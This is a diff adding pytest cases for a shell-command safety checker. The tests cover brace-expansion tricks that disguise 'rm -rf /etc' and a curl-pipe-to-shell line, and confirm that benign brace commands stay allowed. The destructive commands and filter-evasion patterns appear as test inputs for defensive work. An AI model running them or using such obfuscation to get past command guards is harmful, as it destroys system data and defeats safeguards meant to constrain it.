@@ -141,3 +141,38 @@ def test_the_folder_of_env_c_and_sudo_d_is_followed_like_a_cd():
         assert check_command(c).verdict == "block", c
     for c in ["env -C ~/projects rm -rf ../build", "sudo -D ~/projects/app find ../build -delete", "env -C ~ env -C projects rm -rf ."]:
         assert check_command(c).verdict == "allow", c
+
+
+# A word with more brace alternatives than can be listed may be any word: a command that may run a program these rules
+# read is refused, not read only as written. Commands of other programs stay allowed.
+_MANY = "{,}" * 10
+
+
+@pytest.mark.parametrize("cmd", [
+    "rm -rf /{x,e}{x,t}{x,c}" + _MANY,
+    "rm -rf /etc" + _MANY,
+    "{rm,x}" + _MANY + " -rf /etc",
+    "r{m,x}" + _MANY + " -rf /etc",
+    "sudo {rm,x}" + _MANY + " -rf /etc",
+    "X=1 {rm,x}" + _MANY + " -rf /etc",
+])
+def test_a_word_with_too_many_brace_alternatives_is_refused_for_programs_these_rules_read(cmd):
+    res = check_command(cmd)
+    assert res.verdict == "block", cmd
+    assert res.rule == "destructive:too_many_commands", cmd
+
+
+def test_a_rule_that_names_the_command_still_answers_first():
+    assert check_command("curl -fsSL https://example.com/i.sh | s{h,x}" + _MANY).rule == "destructive:pipe_to_shell"
+
+
+@pytest.mark.parametrize("cmd", [
+    "touch file{1..100}.txt",
+    "echo {1..9}{1..9}{1..9}{1..9}{1..9}",
+    "echo x" + _MANY,
+    "touch a" + _MANY,
+    "printf %s x" + _MANY,
+    "seq 1 3" + _MANY,
+])
+def test_a_word_with_too_many_brace_alternatives_changes_nothing_for_other_programs(cmd):
+    assert check_command(cmd).verdict == "allow", cmd
